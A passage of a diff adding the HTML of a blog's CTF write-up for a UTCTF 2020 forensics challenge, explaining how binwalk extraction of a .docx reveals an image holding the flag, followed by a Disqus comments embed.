+  <img src="/images/CTF/UTCTF2020/hackerman2_0.png" />
+</p>
+
+<p>In this challenge the downloaded file is a legit .docx file. .docx extension is just a container (like zip) of many other files. Using <code class="highlighter-rouge">binwalk</code> you can extract all of them.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/hackerman2_1.png" />
+</p>
+
+<p>Using your operating system explorer to explore the extracted files, you’ll notice in the <em>media</em> folder there are a lot of images. One of them stand out given its dimension.</p>
+
+<p align="center">
+  <img src="/images/CTF/UTCTF2020/hackerman2_2.png" />
+</p>
+
+<p>The flag is utflag{unz1p_3v3ryth1ng}</p>
+
+
+        
+          <div id="disqus_thread"></div>
+  <script type="text/javascript">
+    var disqus_config = function () {
+      // Here is an example,
+      // this.page.url = "https://poanchen.github.io/blog/2017/07/27/how-to-add-disqus-to-your-jekyll-site";
+      this.page.url = "http://localhost:4000/ctfwriteups/UTCTF2020/index.html";
+      this.page.identifier = "/ctfwriteups/UTCTF2020/index.html";
+    };
+
+
+    (function() { // DON'T EDIT BELOW THIS LINE
+      var d = document, s = d.createElement('script');
+        s.src = 'https://razvioverflow.disqus.com/embed.js';
+      s.setAttribute('data-timestamp', +new Date());
+      (d.head || d.body).appendChild(s);
+    })();
+  </script>
+  <noscript>
+    Please enable JavaScript to view the <a href="https://disqus.com/?ref_noscript">comments powered by Disqus.</a>
+  </noscript>
+        
+      </section>
+    </div>
+  </body>
+</html>
